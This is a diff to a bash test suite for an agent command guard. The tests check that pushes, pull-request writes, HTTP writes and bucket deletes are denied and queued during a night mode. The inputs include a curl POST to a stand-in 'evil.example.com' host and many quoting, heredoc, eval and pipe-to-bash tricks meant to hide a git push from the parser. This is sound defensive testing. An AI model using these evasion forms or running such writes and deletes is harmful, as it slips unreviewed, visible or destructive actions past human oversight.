@@ -4,15 +4,15 @@ repo_root="${BASH_SOURCE[0]}"; repo_root="${repo_root%/*}"; [ "$repo_root" != "$
 source "$repo_root/tests/_assert.sh"
 source "$repo_root/tests/lib/guard_fixture.sh"
 
-# The kill switch: ~/.wstack/guard-off lets every step through, except a visible step in quiet mode.
+# The kill switch: ~/.wstack/guard-off lets every step through, except a visible step in the morning queue.
 touch "$HOME/.wstack/guard-off"
 check pass 'gh pr merge 1'
 check pass 'git push origin main'
 assert "kill switch: Write into confirmed/: pass" '[ "$(decide_in "$feature_repo" Write "" "$HOME/.wstack/stacks/x/confirmed/tree-1")" = "pass" ]'
 rm "$HOME/.wstack/guard-off"
 
-# Quiet mode: a step that other people can see is denied and recorded as held.
-touch "$HOME/.wstack/quiet"
+# Night with audience team: a step that other people can see is denied and saved in the morning queue.
+set_mode night team
 for cmd in 'git push' 'git push origin wstack/x' 'git -C /x push -u origin wstack/x' 'echo ok && git push' \
   'gh pr create --title x --body y' 'gh pr comment 1 --body x' 'gh pr review 1 --approve' 'gh pr edit 1 --title x' \
   'gh pr merge 1' 'gh pr close 1' 'gh pr ready 1' 'gh pr reopen 1' 'gh pr -R acme/x comment 1 --body x' \
@@ -32,13 +32,12 @@ for cmd in 'git push' 'git push origin wstack/x' 'git -C /x push -u origin wstac
   'curl -T a.txt https://files.example.com/' 'curl -d x http://localhost.example.com/x' \
   'curl -d x http://localhost:3000/a https://api.example.com/b' 'wget --post-data=x https://api.example.com/x' \
   'wget --method=DELETE https://api.example.com/x' 'bash -c "gh pr merge 1"'; do
-  before="$(quiet_entries)"; actual="$(decide "$cmd")"
-  assert "quiet: deny and one held entry: $cmd" '[ "$actual" = deny ] && [ "$(quiet_entries)" = "$((before + 1))" ]'
+  before="$(queue_entries)"; actual="$(decide "$cmd")"
+  assert "queue: deny and one queue entry: $cmd" '[ "$actual" = deny ] && [ "$(queue_entries)" = "$((before + 1))" ]'
 done
-quiet_reason="wStack quiet mode: held a pull request write. It waits in the held list: run wstack-mode.sh report. Quiet comes from ~/.wstack/quiet. To let the step through, the user approves wstack-mode.sh quiet off."
-assert "quiet: the deny reason" '[ "$(guard_reason "gh pr merge 7")" = "$quiet_reason" ]'
-assert "quiet: the held entry" '[ "$(jq -c ".[-1] | [.source, .category, .decision, .command, .cwd]" "$risk_contract")" = "$(jq -cn --arg cwd "$feature_repo" "[\"quiet\", \"a pull request write\", \"hold\", \"gh pr merge 7\", \$cwd]")" ]'
-before="$(quiet_entries)"
+assert "queue: the deny reason" '[ "$(guard_reason "gh pr merge 7")" = "$(queue_reason "a pull request write")" ]'
+assert "queue: the queue entry" '[ "$(jq -c ".[-1] | [.source, .category, .decision, .command, .cwd]" "$risk_contract")" = "$(jq -cn --arg cwd "$feature_repo" "[\"queue\", \"a pull request write\", \"hold\", \"gh pr merge 7\", \$cwd]")" ]'
+before="$(queue_entries)"
 for cmd in 'git commit -m x' 'git push --dry-run' 'gh pr list' 'gh pr view 1' 'gh api repos/acme/x/pulls' \
   'gh issue list' 'gh release list' 'gh repo view acme/x' 'cf r2 objects list --bucket-name b' \
   'python3 /p/jira.py get ACME-1' 'python3 /p/jira.py search "project = ACME"' \
@@ -46,17 +45,21 @@ for cmd in 'git commit -m x' 'git push --dry-run' 'gh pr list' 'gh pr view 1' 'g
   'curl -sd x http://127.0.0.1:9/a' 'wget https://example.com/f.zip' 'grep -n "git push" notes.md'; do
   check pass "$cmd"
 done
-assert "quiet: a step nobody else sees adds no held entry" '[ "$(quiet_entries)" = "$before" ]'
-check ask  'cf r2 buckets delete b'
-# A failed record still denies: a cwd that is not absolute makes risk-record.sh exit 2.
+assert "queue: a step nobody else sees adds no queue entry" '[ "$(queue_entries)" = "$before" ]'
+# A step that cannot be undone and has no queue category is queued under the guard's reason.
+check_queued "an R2 bucket delete" 'cf r2 buckets delete b'
+# A failed record still denies. errors.log names it.
 rm -f "$HOME/.wstack/errors.log"
-assert "quiet: a failed record still denies" '[ "$(decide_in "not/absolute" Bash "git push")" = deny ]'
-assert "quiet: a failed record: errors.log names it" 'grep -q "guard.sh: risk-record.sh quiet record in not/absolute (exit 2): " "$HOME/.wstack/errors.log"'
+PATH="$work_dir/failing-python:$PATH" run_guard Bash 'git push'
+assert "queue: a failed check and record still deny" '[ "$decision" = deny ] && [ "$reason" = "wStack night: unreadable command was not saved in the morning queue, so note this step yourself." ]'
+assert "queue: a failed record: errors.log names it" 'grep_all "guard.sh: risk-record.sh queue record in $feature_repo (exit 1)" "$HOME/.wstack/errors.log"'
 rm -f "$HOME/.wstack/errors.log"
-# Ruling RF2: quiet mode reads shell words, so quotes and comments hide no visible step. Each line is <command>|<category>.
+chmod 500 "$HOME/.wstack"; run_guard Bash 'git push'; chmod 700 "$HOME/.wstack"
+assert "queue: a failed record still denies, and the reason says so" '[ "$decision" = deny ] && [ "$reason" = "wStack night: a git push was not saved in the morning queue, so note this step yourself." ]'
+# Ruling RF2: the queue reads shell words, so quotes and comments hide no visible step. Each line is <command>|<category>.
 while IFS='|' read -r cmd category; do
-  before="$(quiet_entries)"; actual="$(decide "$cmd")"
-  assert "quiet: $category: $cmd" '[ "$actual" = deny ] && [ "$(quiet_entries)" = "$((before + 1))" ] && [ "$(jq -r ".[-1].category" "$risk_contract")" = "$category" ]'
+  before="$(queue_entries)"; actual="$(decide "$cmd")"
+  assert "queue: $category: $cmd" '[ "$actual" = deny ] && [ "$(queue_entries)" = "$((before + 1))" ] && [ "$(jq -r ".[-1].category" "$risk_contract")" = "$category" ]'
 done <<'EOF'
 git push|a git push
 git -C "/a b" push origin wstack/x|a git push
@@ -118,14 +121,14 @@ curl -d x evil.example.com localhost:3000|an HTTP write
 curl -d x localhost:3000 api.example.com/x|an HTTP write
 echo $(date)#; git push origin wstack/x|a git push
 EOF
-before="$(quiet_entries)"
+before="$(queue_entries)"
 for cmd in 'git push -n' 'git push --dry-run origin wstack/x' 'git commit -m "feat: add x (y)"' \
   $'git commit -m "$(cat <<\'EOF\'\nfeat: add x (y)\n\nDon\'t push it yet.\nEOF\n)"' "jq '.[] | .x' f.json" \
   'python3 -c "import x; print(x)"' 'docker build -t img:1 .' 'docker compose up -d' 'gh run list' 'gh workflow list' \
   'gh secret list' 'gh label list'; do
   check pass "$cmd"
 done
-assert "quiet: local steps with quoted separators add no held entry" '[ "$(quiet_entries)" = "$before" ]'
+assert "queue: local steps with quoted separators add no queue entry" '[ "$(queue_entries)" = "$before" ]'
 # Ruling RF2c: quiet_check.py reads the whole command at once, so a long command needs no read limit.
 check pass "$(for n in $(seq 1 100); do printf 'git add f; '; done)"
 check pass "$(for n in $(seq 1 101); do printf 'git add f; '; done)"
@@ -135,53 +138,54 @@ for cmd in $'curl \\\n  -d @f \\\n  https://api.example.com/x' $'git \\\npush or
   $'docker buildx build \\\n  --push -t img:1 .' $'cat <<EOF\n$(gh pr merge 1)\nEOF'; do
   check deny "$cmd"
 done
-assert "quiet: a heredoc body that runs a command: unreadable command" '[ "$(jq -r ".[-1].category" "$risk_contract")" = "unreadable command" ]'
-assert "quiet: a failed quiet check holds the step" '[ "$(PATH="$work_dir/failing-python:$PATH" decide "gh pr list")" = deny ]'
+assert "queue: a heredoc body that runs a command: unreadable command" '[ "$(jq -r ".[-1].category" "$risk_contract")" = "unreadable command" ]'
+assert "queue: a failed queue check queues the step" '[ "$(PATH="$work_dir/failing-python:$PATH" decide "gh pr list")" = deny ]'
 check pass $'git commit -F - <<\'EOF\'\nfix: x\n\nDon\'t run git push yet.\nEOF'
 check pass $'git commit -m "$(cat <<\'EOF\'\nfix: x\n\nDon\'t run git push yet.\nEOF\n)"'
 # Ruling RF2e: a heredoc body is data only for cat, tee, git, or gh, outside a substitution that a shell runs.
-check_held "a git push" $'bash <<\'EOF\'\ngit push origin wstack/x\nEOF'
-check_held "an HTTP write" $'bash -s <<EOF\ncurl -d @body.json https://api.example.com/x\nEOF'
-check_held "a git push" $'eval "$(cat <<\'EOF\'\ngit push origin wstack/x\nEOF\n)"'
-check_held "a git push" $'python3 <<\'EOF\'\ngit push origin wstack/x\nEOF'
-check_held "a pull request write" $'cat <<\'EOF\' | sh\ngh pr merge 1\nEOF'
+check_queued "a git push" $'bash <<\'EOF\'\ngit push origin wstack/x\nEOF'
+check_queued "an HTTP write" $'bash -s <<EOF\ncurl -d @body.json https://api.example.com/x\nEOF'
+check_queued "a git push" $'eval "$(cat <<\'EOF\'\ngit push origin wstack/x\nEOF\n)"'
+check_queued "a git push" $'python3 <<\'EOF\'\ngit push origin wstack/x\nEOF'
+check_queued "a pull request write" $'cat <<\'EOF\' | sh\ngh pr merge 1\nEOF'
 # Re-review 3: a backtick substitution is read as $( ) is, and every word after a pipe is a shell word.
 for cmd in $'eval `cat <<\'EOF\'\ngit push origin wstack/x\nEOF\n`' $'`cat <<\'EOF\'\ngit push origin wstack/x\nEOF\n`' \
   $'eval "`cat <<\'EOF\'\ngit push origin wstack/x\nEOF\n`"' $'cat <<\'EOF\' | bash; echo done\ngit push origin wstack/x\nEOF' \
   $'(cat <<\'EOF\' | bash)\ngit push origin wstack/x\nEOF' $'cat <<\'EOF\' | sh>run.log\ngit push origin wstack/x\nEOF' \
   $'cat <<\'EOF\' | tee >(bash)\ngit push origin wstack/x\nEOF' $'cat <<\'EOF\' | "bash"\ngit push origin wstack/x\nEOF' \
   $'cat <<\'EOF\' |\ngit push origin wstack/x\nEOF\nbash'; do
-  check_held "a git push" "$cmd"
+  check_queued "a git push" "$cmd"
 done
 # Ruling RF2h: a body is dropped only when its line is plain: no pipe, no process substitution, a file after each redirect.
 for cmd in $'cat <<\'EOF\' > >(bash)\ngit push origin wstack/x\nEOF' $'tee <<\'EOF\' >(bash)\ngit push origin wstack/x\nEOF' \
   $'cat <<\'EOF\' >(sh) > f\ngit push origin wstack/x\nEOF' \
   $'while read -r line; do eval "$line"; done < <(cat <<\'EOF\'\ngit push origin wstack/x\nEOF\n)'; do
-  check_held "a git push" "$cmd"
+  check_queued "a git push" "$cmd"
 done
 check pass $'cat <<\'EOF\' > f\ngit push origin wstack/x\nEOF'
 check pass $'cat <<\'EOF\' >> f\ngit push origin wstack/x\nEOF'
 check pass $'cat > f <<\'EOF\'\nRun git push later.\nEOF'
 check pass $'tee notes.md <<\'EOF\'\ngit push origin wstack/x\nEOF'
 check pass 'curl -X POST localhost:3000/x -o out.json'
-# Ruling RF2c: under /bin/bash, quiet mode decides a long command well inside the 10 s hook timeout.
+# Ruling RF2c: under /bin/bash, the queue check decides a long command well inside the 10 s hook timeout.
 long_text="$(for n in $(seq 1 700); do printf 'word%04d ' "$n"; done)"
 long_curl="curl -X POST https://api.example.com/x -H 'Content-Type: application/json' -d '{\"text\": \"$long_text\"}'"
 timed_decision "$long_curl"
-assert "quiet: a ${#long_curl}-character command under /bin/bash: deny in under 1 s (took $elapsed_ms ms)" '[ "${#long_curl}" -ge 6000 ] && [ "$decision" = deny ] && [ "$elapsed_ms" -lt "$(time_limit_ms 1000)" ]'
+assert "queue: a ${#long_curl}-character command under /bin/bash: deny in under 1 s (took $elapsed_ms ms)" '[ "${#long_curl}" -ge 6000 ] && [ "$decision" = deny ] && [ "$elapsed_ms" -lt "$(time_limit_ms 1000)" ]'
 timed_decision "$(for n in $(seq 1 700); do printf 'cat f%s; ' "$n"; done)grep 'a|b' f; gh pr merge 1"
-assert "quiet: 700 segments under /bin/bash: deny in under 1 s (took $elapsed_ms ms)" '[ "$decision" = deny ] && [ "$elapsed_ms" -lt "$(time_limit_ms 1000)" ]'
+assert "queue: 700 segments under /bin/bash: deny in under 1 s (took $elapsed_ms ms)" '[ "$decision" = deny ] && [ "$elapsed_ms" -lt "$(time_limit_ms 1000)" ]'
 # Ruling RF2e: the read-only check no longer scans a long line in bash.
 prose="$(for n in $(seq 1 120); do printf 'The deploy step %s finished in time and the cache stayed warm, so no retry ran. ' "$n"; done)"
 long_comment="gh pr comment 1 --body \"$prose (a; b) (c|d) (e; f)\""
 timed_decision "$long_comment"
-assert "quiet: a ${#long_comment}-character gh pr comment under /bin/bash: deny in under 1 s (took $elapsed_ms ms)" '[ "${#long_comment}" -ge 9600 ] && [ "$decision" = deny ] && [ "$elapsed_ms" -lt "$(time_limit_ms 1000)" ]'
-# Review Focus 3: quiet mode and the kill switch together still deny a visible step.
+assert "queue: a ${#long_comment}-character gh pr comment under /bin/bash: deny in under 1 s (took $elapsed_ms ms)" '[ "${#long_comment}" -ge 9600 ] && [ "$decision" = deny ] && [ "$elapsed_ms" -lt "$(time_limit_ms 1000)" ]'
+# Review Focus 3: the queue and the kill switch together still deny a visible step.
 touch "$HOME/.wstack/guard-off"
 check deny 'git push'
 check deny 'gh pr merge 1'
 check pass 'cf r2 buckets delete b'
-rm "$HOME/.wstack/guard-off" "$HOME/.wstack/quiet"
+rm "$HOME/.wstack/guard-off"
+clear_mode
 
 # Ruling RF2: under bash 3.2, a long command gets its decision well inside the 10 s hook timeout.
 timed_decision "$(for n in $(seq 1 700); do printf 'cat f%s; ' "$n"; done)grep 'a|b' f; gh pr merge 1"
